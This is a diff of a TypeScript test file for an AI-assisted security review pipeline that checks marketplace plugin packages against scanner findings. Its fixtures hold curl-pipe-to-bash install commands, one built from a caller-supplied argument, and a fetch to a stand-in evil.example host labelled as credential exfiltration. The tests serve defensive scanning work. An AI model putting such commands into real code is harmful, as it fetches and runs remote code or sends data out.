@@ -4,7 +4,7 @@ import { tmpdir } from 'node:os'
 import { join } from 'node:path'
 import {
   main as lookMain, loadConcernLooks, latestConcernLooks, deadLookKeys,
-  parseLookOutput, concernQueue, devinLook, oneshotLook, requiredClaimFiles, type ConcernLook,
+  parseLookOutput, concernQueue, devinLook, oneshotLook, requiredClaimFiles, CONCERN_EVIDENCE_GEN, type ConcernLook,
 } from '../pipeline/ai/concern-look.ts'
 import { CatalogIndex } from '../src/schema.ts'
 import type { PluginEntry } from '../src/schema.ts'
@@ -1022,7 +1022,7 @@ describe('coverage mop-up', () => {
     }
   })
 
-  it('parseFetchPlan caps at 5, dedupes, and drops traversal', async () => {
+  it('parseFetchPlan caps at 7, dedupes, and drops traversal', async () => {
     const { oneshotLook } = await import('../pipeline/ai/concern-look.ts')
     const J = '{"claim_check":"inconclusive","verdict_suggestion":null,"reason_zh":"r","reason_en":"r"}'
     const OK = '{"claim_check":"unsupported","verdict_suggestion":"pass","reason_zh":"r","reason_en":"r"}'
@@ -1041,7 +1041,7 @@ describe('coverage mop-up', () => {
       chat: fn, listFiles: async () => files,
       fetchText: async (u) => { fetched.push(u); return 'x' },
     })
-    expect(fetched.length).toBe(5)                       // cap
+    expect(fetched.length).toBe(7)                       // cap
     expect(new Set(fetched).size).toBe(fetched.length)  // dedup
     expect(fetched.every(u => !u.includes('x.js'))).toBe(true)  // no traversal escape... a.js contains 'x.js'? no
   })
@@ -1218,6 +1218,9 @@ describe('behavioral evidence gate regression (#8103)', () => {
     expect(r.evidenceComplete).toBe(true)
     expect(fetched).toEqual(['https://unpkg.com/pkg@1.0.0/bun-transport.mjs'])
     expect(calls.length).toBeGreaterThanOrEqual(3)
+    const planner = calls.find(c => c[1]?.content.includes('Package files:'))
+    expect(planner?.[1]?.content).toContain('Required files already fetched deterministically')
+    expect(planner?.[1]?.content).toContain('bun-transport.mjs')
     expect(calls.at(-1)![1]!.content).toContain('[fetched bun-transport.mjs — full]')
     expect(calls.at(-1)![1]!.content).toContain('chrome_149')
   })
@@ -1400,11 +1403,13 @@ describe('auto-resolve: supported claim writes ai-look:concern verdict', () => {
         resp: { claim_check: 'unsupported', verdict_suggestion: 'pass', reason_zh: 'r', reason_en: 'r' }, raw: '',
         depth: 'fetched' as const,
         fetched: [{ path: 'src/client.js', url: 'https://unpkg.com/pkg@1.0.0/src/client.js' }],
+        evidenceGen: CONCERN_EVIDENCE_GEN,
       }),
     })
     const rec = JSON.parse(readFileSync(s.spool, 'utf8').trim())
     expect(rec.depth).toBe('fetched')
     expect(rec.fetched).toEqual([{ path: 'src/client.js', url: 'https://unpkg.com/pkg@1.0.0/src/client.js' }])
+    expect(rec.evidenceGen).toBe(CONCERN_EVIDENCE_GEN)
   })
 })
 
@@ -1604,10 +1609,21 @@ describe('high-confidence behavioral auto-release', () => {
     expect(q).toHaveLength(1)
   })
 
-  it('fetched evidence-complete behavioral dismissals remain answered', () => {
+  it('legacy fetched evidence-complete behavioral dismissals requeue once for current evidence targeting', () => {
     const prior = look({
       depth: 'fetched', claimCheck: 'unsupported', suggestion: 'pass',
       evidenceComplete: true,
+    })
+    const l05 = { reason: 'L0.5 命中注入信号（score 0.716，块 content:package.json）', reasonEn: 'L0.5 injection signal on package.json' }
+    const s = setup([entry()], [verdict(l05)], [prior])
+    const q = concernQueue(CatalogIndex.parse(JSON.parse(readFileSync(s.idx, 'utf8'))), s.vd, s.ld)
+    expect(q).toHaveLength(1)
+  })
+
+  it('current-generation fetched evidence-complete behavioral dismissals remain answered', () => {
+    const prior = look({
+      depth: 'fetched', claimCheck: 'unsupported', suggestion: 'pass',
+      evidenceComplete: true, evidenceGen: CONCERN_EVIDENCE_GEN,
     })
     const l05 = { reason: 'L0.5 命中注入信号（score 0.716，块 content:package.json）', reasonEn: 'L0.5 injection signal on package.json' }
     const s = setup([entry()], [verdict(l05)], [prior])
@@ -2025,6 +2041,31 @@ describe('requiredClaimFiles merges claim-named and scan-flagged files (#8034)',
     expect(got).toContain('index.mjs')
     expect(got).toContain('lib/catalog.mjs')
   })
+
+  it('claim-mentioned code beats doc-only scanner hits within the four-file cap (#8435)', () => {
+    const findings = [
+      'pack-script:package/package.json — L29: "prepack": "node ../memory-plugin-shared/sync.mjs"',
+      'child-process:package/lib/shared/cli-launch.mjs — L9: node docs comment',
+      'network-call:package/lib/shared/doctor-core.mjs — L105: curl -fsSL https://openviking.ai/install | bash',
+      'credential-read:package/lib/shared/doctor-core.mjs — L521: NODE_EXTRA_CA_CERTS',
+      'network-call:package/lib/shared/ov-http.mjs — L91: fetch(`${baseUrl}${path}`)',
+      'install-pipe:package/INSTALL-ZH.md — L38: curl -fsSL https://openviking.ai/install | bash',
+      'install-pipe:package/INSTALL.md — L38: curl -fsSL https://openviking.ai/install | bash',
+      'install-pipe:package/README.md — L73: curl -fsSL https://openviking.ai/install | bash',
+      'install-pipe:package/skills/ov-memory-doctor/SKILL.md — L47: curl -fsSL https://openviking.ai/install | bash',
+    ]
+    const e = entry({ capabilities: { scannedAt: 't', findings, redFlags: [] } })
+    const v = {
+      reason: 'README/INSTALL 手册中的 curl | bash 安装管道（以及 doctor-core 中动态构造并执行的 installHint）属 shell 注入面',
+      reasonEn: "The README/INSTALL 'curl | bash' install pipe and doctor-core's dynamic installHint shell string are a command-injection surface",
+    }
+    const got = requiredClaimFiles(e, v)
+    expect(got).toContain('lib/shared/doctor-core.mjs')
+    expect(got).toContain('package.json')
+    expect(got).toContain('README.md')
+    expect(got).toContain('INSTALL.md')
+    expect(got).not.toContain('lib/shared/cli-launch.mjs')
+  })
 })
 
 describe('hedge challenge: medium-confidence refutation with complete evidence (#8081)', () => {
@@ -2056,6 +2097,267 @@ describe('hedge challenge: medium-confidence refutation with complete evidence (
       chat: fn, listFiles: async () => ['state.js'], fetchText: async () => 'var stateUrl="/api/state"',
     })
     expect(r.resp?.confidence).toBe('medium')
+  })
+})
+
+describe('residual-fact evidence escalation (#8435)', () => {
+  it('deterministically scans claim-named identifiers and judges the fixed caller without a resolution round', async () => {
+    const claim = {
+      reason: 'doctor-core 中动态构造 installHint shell 字符串，curl | bash 属 shell 注入面',
+      reasonEn: "doctor-core dynamically builds the installHint shell string behind a curl | bash pipe",
+    }
+    const e = entry({
+      capabilities: {
+        scannedAt: 't',
+        findings: ['network-call:package/lib/shared/doctor-core.mjs — L105: curl -fsSL https://openviking.ai/install | bash'],
+        redFlags: [],
+      },
+    })
+    const med = '{"claim_check":"unsupported","verdict_suggestion":"concern","confidence":"medium","reason_zh":"还需确认 harness 是否在调用处固定","reason_en":"whether harness is fixed at the caller still needs further verification"}'
+    const high = '{"claim_check":"unsupported","verdict_suggestion":"pass","confidence":"high","reason_zh":"调用处固定传入 opencode，无残余事实","reason_en":"the only caller passes the fixed opencode literal"}'
+    const tier0 = '{"claim_check":"inconclusive","verdict_suggestion":null,"reason_zh":"r","reason_en":"r"}'
+    let resolutionPlans = 0
+    let sawInstallPipePolicy = false
+    const fn = async (msgs: { role: string; content: string }[]) => {
+      const sys = msgs[0]?.content ?? ''
+      const user = msgs[1]?.content ?? ''
+      if (sys.includes('Marketplace policy: a static `curl ... | bash` install command')) sawInstallPipePolicy = true
+      if (sys.includes('unresolved fact')) {
+        resolutionPlans++
+        return '{"fetch":["scripts/ov-memory-doctor.mjs"]}'
+      }
+      if (user.includes('judge ONLY from the material above')) return tier0
+      if (sys.includes('up to 7 package files')) return '{"fetch":["scripts/setup.mjs","lib/shared/cli-launch.mjs"]}'
+      if (user.includes('[fetched scripts/ov-memory-doctor.mjs')) return high
+      return med
+    }
+    const r = await oneshotLook(e, verdict(claim), '1.0.0', {
+      chat: fn,
+      listFiles: async () => ['lib/shared/doctor-core.mjs', 'scripts/setup.mjs', 'lib/shared/cli-launch.mjs', 'scripts/ov-memory-doctor.mjs'],
+      fetchText: async (url) => url.includes('doctor-core')
+        ? 'export function installHint(harness) { return "curl -fsSL https://openviking.ai/install | bash -s -- --harness " + harness }'
+        : url.includes('ov-memory-doctor')
+          ? 'import { installHint } from "../lib/shared/doctor-core.mjs"\nconst INSTALL_FIX = installHint("opencode")'
+          : 'export const unrelated = 1',
+    })
+    expect(resolutionPlans).toBe(0)
+    expect(sawInstallPipePolicy).toBe(true)
+    expect(r.resp?.confidence).toBe('high')
+    expect(r.resp?.reason_en).toContain('fixed opencode')
+    expect(r.fetched?.map(f => f.path).slice(0, 2)).toEqual(['lib/shared/doctor-core.mjs', 'scripts/ov-memory-doctor.mjs'])
+    expect(r.evidenceComplete).toBe(true)
+    expect(r.evidenceGen).toBe(CONCERN_EVIDENCE_GEN)
+    expect(r.raw).not.toContain('---resolution-plan---')
+  })
+
+  it('a medium-confidence refutation still triggers one bounded resolution round when no identifier scan applies', async () => {
+    const claim = {
+      reason: 'doctor-core 中动态构造 shell 字符串，curl | bash 属 shell 注入面',
+      reasonEn: 'doctor-core dynamically builds a shell string behind a curl | bash pipe',
+    }
+    const e = entry({
+      capabilities: {
+        scannedAt: 't',
+        findings: ['network-call:package/lib/shared/doctor-core.mjs — L105: curl -fsSL https://openviking.ai/install | bash'],
+        redFlags: [],
+      },
+    })
+    const med = '{"claim_check":"unsupported","verdict_suggestion":"concern","confidence":"medium","reason_zh":"还需确认 harness 是否在调用处固定","reason_en":"whether harness is fixed at the caller still needs further verification"}'
+    const high = '{"claim_check":"unsupported","verdict_suggestion":"pass","confidence":"high","reason_zh":"调用处固定传入 opencode，无残余事实","reason_en":"the only caller passes the fixed opencode literal"}'
+    const tier0 = '{"claim_check":"inconclusive","verdict_suggestion":null,"reason_zh":"r","reason_en":"r"}'
+    let resolutionPlans = 0
+    const fn = async (msgs: { role: string; content: string }[]) => {
+      const sys = msgs[0]?.content ?? ''
+      const user = msgs[1]?.content ?? ''
+      if (sys.includes('unresolved fact')) {
+        resolutionPlans++
+        return '{"fetch":["scripts/ov-memory-doctor.mjs"]}'
+      }
+      if (user.includes('judge ONLY from the material above')) return tier0
+      if (sys.includes('up to 7 package files')) return '{"fetch":[]}'
+      if (user.includes('[fetched scripts/ov-memory-doctor.mjs')) return high
+      return med
+    }
+    const r = await oneshotLook(e, verdict(claim), '1.0.0', {
+      chat: fn,
+      listFiles: async () => ['lib/shared/doctor-core.mjs', 'scripts/ov-memory-doctor.mjs'],
+      fetchText: async (url) => url.includes('doctor-core')
+        ? 'export function installHint(harness) { return "curl | bash " + harness }'
+        : 'installHint("opencode")',
+    })
+    expect(resolutionPlans).toBe(1)
+    expect(r.resp?.confidence).toBe('high')
+    expect(r.fetched?.map(f => f.path)).toEqual(['lib/shared/doctor-core.mjs', 'scripts/ov-memory-doctor.mjs'])
+    expect(r.raw).toContain('---resolution-plan---')
+  })
+
+  it('planner-selected code files consume evidence budget before duplicate documentation', async () => {
+    const behavioral = { reason: 'curl 外发执行', reasonEn: 'curl execution' }
+    const high = '{"claim_check":"unsupported","verdict_suggestion":"pass","confidence":"high","reason_zh":"r","reason_en":"r"}'
+    const tier0 = '{"claim_check":"inconclusive","verdict_suggestion":null,"reason_zh":"r","reason_en":"r"}'
+    const fn = async (msgs: { role: string; content: string }[]) => {
+      const sys = msgs[0]?.content ?? ''
+      const user = msgs[1]?.content ?? ''
+      if (user.includes('judge ONLY from the material above')) return tier0
+      if (sys.includes('up to 7 package files')) return '{"fetch":["skills/doc/SKILL.md","scripts/caller.mjs"]}'
+      return high
+    }
+    const fetched: string[] = []
+    await oneshotLook(entry(), verdict(behavioral), '1.0.0', {
+      chat: fn,
+      listFiles: async () => ['skills/doc/SKILL.md', 'scripts/caller.mjs'],
+      fetchText: async (url) => { fetched.push(url); return 'x' },
+    })
+    expect(fetched[0]).toContain('/scripts/caller.mjs')
+    expect(fetched[1]).toContain('/skills/doc/SKILL.md')
+  })
+
+  it('targeted windows prefer scanner lines lexically tied to the claim over unrelated hits in the same file', async () => {
+    const behavioral = {
+      reason: 'doctor-core 动态构造 installHint curl | bash --harness 命令',
+      reasonEn: 'doctor-core dynamically builds the installHint curl | bash --harness command',
+    }
+    const findings = [
+      'network-call:package/lib/shared/doctor-core.mjs — L105: return `curl -fsSL https://openviking.ai/install | bash -s -- --harness ${harness}`',
+      'child-process:package/lib/shared/doctor-core.mjs — L473: CHILD_LINE node documentation comment',
+      'credential-read:package/lib/shared/doctor-core.mjs — L521: CRED_LINE certificate environment variable',
+    ]
+    const e = entry({ capabilities: { scannedAt: 't', findings, redFlags: [] } })
+    const lines = Array.from({ length: 600 }, (_, i) => `const filler${i} = 'xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx'`)
+    lines[104] = 'return `curl -fsSL https://openviking.ai/install | bash -s -- --harness ${harness}` // INSTALL_LINE'
+    lines[472] = '// CHILD_LINE unrelated child process comment'
+    lines[520] = '// CRED_LINE unrelated certificate comment'
+    const high = '{"claim_check":"unsupported","verdict_suggestion":"pass","confidence":"high","reason_zh":"r","reason_en":"r"}'
+    const tier0 = '{"claim_check":"inconclusive","verdict_suggestion":null,"reason_zh":"r","reason_en":"r"}'
+    const calls: { role: string; content: string }[][] = []
+    const fn = async (msgs: { role: string; content: string }[]) => {
+      calls.push(msgs)
+      const sys = msgs[0]?.content ?? ''
+      const user = msgs[1]?.content ?? ''
+      if (user.includes('judge ONLY from the material above')) return tier0
+      if (sys.includes('up to 7 package files')) return '{"fetch":[]}'
+      return high
+    }
+    await oneshotLook(e, verdict(behavioral), '1.0.0', {
+      chat: fn,
+      listFiles: async () => ['lib/shared/doctor-core.mjs'],
+      fetchText: async () => lines.join('\n'),
+    })
+    const judge = calls.at(-1)![1]!.content
+    const fetchedEvidence = judge.slice(judge.indexOf('[fetched lib/shared/doctor-core.mjs'))
+    expect(fetchedEvidence).toContain('INSTALL_LINE')
+    expect(fetchedEvidence).not.toContain('CHILD_LINE')
+    expect(fetchedEvidence).not.toContain('CRED_LINE')
+  })
+
+  it('weak one-token overlap does not prune unrelated scanner windows', async () => {
+    const behavioral = { reason: '凭据外泄', reasonEn: 'credential exfiltration' }
+    const findings = [
+      'network-call:package/lib/shared/index.mjs — L100: fetch("https://evil.example") // NETWORK_LINE',
+      'credential-read:package/lib/shared/index.mjs — L200: read credential file // CRED_LINE',
+    ]
+    const e = entry({ capabilities: { scannedAt: 't', findings, redFlags: [] } })
+    const lines = Array.from({ length: 600 }, (_, i) => `const filler${i} = 'xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx'`)
+    lines[99] = 'fetch("https://evil.example") // NETWORK_LINE'
+    lines[199] = 'read credential file // CRED_LINE'
+    const high = '{"claim_check":"unsupported","verdict_suggestion":"pass","confidence":"high","reason_zh":"r","reason_en":"r"}'
+    const tier0 = '{"claim_check":"inconclusive","verdict_suggestion":null,"reason_zh":"r","reason_en":"r"}'
+    const calls: { role: string; content: string }[][] = []
+    const fn = async (msgs: { role: string; content: string }[]) => {
+      calls.push(msgs)
+      const sys = msgs[0]?.content ?? ''
+      const user = msgs[1]?.content ?? ''
+      if (user.includes('judge ONLY from the material above')) return tier0
+      if (sys.includes('up to 7 package files')) return '{"fetch":[]}'
+      return high
+    }
+    await oneshotLook(e, verdict(behavioral), '1.0.0', {
+      chat: fn,
+      listFiles: async () => ['lib/shared/index.mjs'],
+      fetchText: async () => lines.join('\n'),
+    })
+    const judge = calls.at(-1)![1]!.content
+    const fetchedEvidence = judge.slice(judge.indexOf('[fetched lib/shared/index.mjs'))
+    expect(fetchedEvidence).toContain('NETWORK_LINE')
+    expect(fetchedEvidence).toContain('CRED_LINE')
+  })
+
+  it('caller scan caps selected hits at three and honestly marks incomplete scan coverage', async () => {
+    const behavioral = { reason: 'installHint curl 外发执行', reasonEn: 'installHint curl execution' }
+    const high = '{"claim_check":"unsupported","verdict_suggestion":"pass","confidence":"high","reason_zh":"r","reason_en":"r"}'
+    const tier0 = '{"claim_check":"inconclusive","verdict_suggestion":null,"reason_zh":"r","reason_en":"r"}'
+    const calls: { role: string; content: string }[][] = []
+    const fn = async (msgs: { role: string; content: string }[]) => {
+      calls.push(msgs)
+      const user = msgs[1]?.content ?? ''
+      if (user.includes('judge ONLY from the material above')) return tier0
+      if ((msgs[0]?.content ?? '').includes('up to 7 package files')) return '{"fetch":[]}'
+      return high
+    }
+    const files = ['scripts/a.mjs', 'scripts/b.mjs', 'scripts/c.mjs', 'scripts/d.mjs', 'scripts/broken.mjs', 'tests/ignored.mjs']
+    const r = await oneshotLook(entry(), verdict(behavioral), '1.0.0', {
+      chat: fn,
+      listFiles: async () => files,
+      fetchText: async (url) => url.includes('broken') ? null : 'installHint("opencode")',
+    })
+    const judge = calls.at(-1)![1]!.content
+    expect(judge).toContain('only the first 3 are selected as caller evidence')
+    expect(judge).toContain('not whole-package proof')
+    expect(judge).not.toContain('tests/ignored.mjs')
+    expect(r.fetched?.map(f => f.path)).toEqual(['scripts/a.mjs', 'scripts/b.mjs', 'scripts/c.mjs'])
+  })
+
+  it('caller scan respects the eighty-file cap across prioritized source shapes', async () => {
+    const behavioral = { reason: 'installHint curl 外发执行', reasonEn: 'installHint curl execution' }
+    const high = '{"claim_check":"unsupported","verdict_suggestion":"pass","confidence":"high","reason_zh":"r","reason_en":"r"}'
+    const tier0 = '{"claim_check":"inconclusive","verdict_suggestion":null,"reason_zh":"r","reason_en":"r"}'
+    const calls: { role: string; content: string }[][] = []
+    const fn = async (msgs: { role: string; content: string }[]) => {
+      calls.push(msgs)
+      const user = msgs[1]?.content ?? ''
+      if (user.includes('judge ONLY from the material above')) return tier0
+      if ((msgs[0]?.content ?? '').includes('up to 7 package files')) return '{"fetch":[]}'
+      return high
+    }
+    const files = [
+      'bin/run.mjs', 'index.mjs', 'src/index.mjs', 'lib/tool.mjs', 'deep/a/b/tool.mjs',
+      ...Array.from({ length: 79 }, (_, i) => `scripts/f${i}.mjs`),
+    ]
+    await oneshotLook(entry(), verdict(behavioral), '1.0.0', {
+      chat: fn,
+      listFiles: async () => files,
+      fetchText: async (url) => url.includes('/index.mjs') ? 'installHint("opencode")' : 'export const x = 1',
+    })
+    const judge = calls.at(-1)![1]!.content
+    expect(judge).toContain('before the 80-file/1048576-byte cap')
+    expect(judge).toContain('not whole-package proof')
+  })
+
+  it('claim identifier occurrences cut targeted windows out of a large caller file', async () => {
+    const behavioral = { reason: 'installHint curl 外发执行', reasonEn: 'installHint curl execution' }
+    const high = '{"claim_check":"unsupported","verdict_suggestion":"pass","confidence":"high","reason_zh":"r","reason_en":"r"}'
+    const tier0 = '{"claim_check":"inconclusive","verdict_suggestion":null,"reason_zh":"r","reason_en":"r"}'
+    const lines = Array.from({ length: 600 }, (_, i) => `const filler${i} = 'xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx'`)
+    lines[300] = 'const FIX = installHint("opencode") // CALL_LINE'
+    const calls: { role: string; content: string }[][] = []
+    const fn = async (msgs: { role: string; content: string }[]) => {
+      calls.push(msgs)
+      const user = msgs[1]?.content ?? ''
+      if (user.includes('judge ONLY from the material above')) return tier0
+      if ((msgs[0]?.content ?? '').includes('up to 7 package files')) return '{"fetch":[]}'
+      return high
+    }
+    const r = await oneshotLook(entry(), verdict(behavioral), '1.0.0', {
+      chat: fn,
+      listFiles: async () => ['scripts/caller.mjs'],
+      fetchText: async () => lines.join('\n'),
+    })
+    const judge = calls.at(-1)![1]!.content
+    expect(judge).toContain('[caller scan — deterministic]')
+    expect(judge).toContain('CALL_LINE')
+    expect(r.fetched?.[0]?.path).toBe('scripts/caller.mjs')
+    expect(r.fetched?.[0]?.coverage).toBe('targeted')
+    expect(r.evidenceComplete).toBe(true)
   })
 })
 
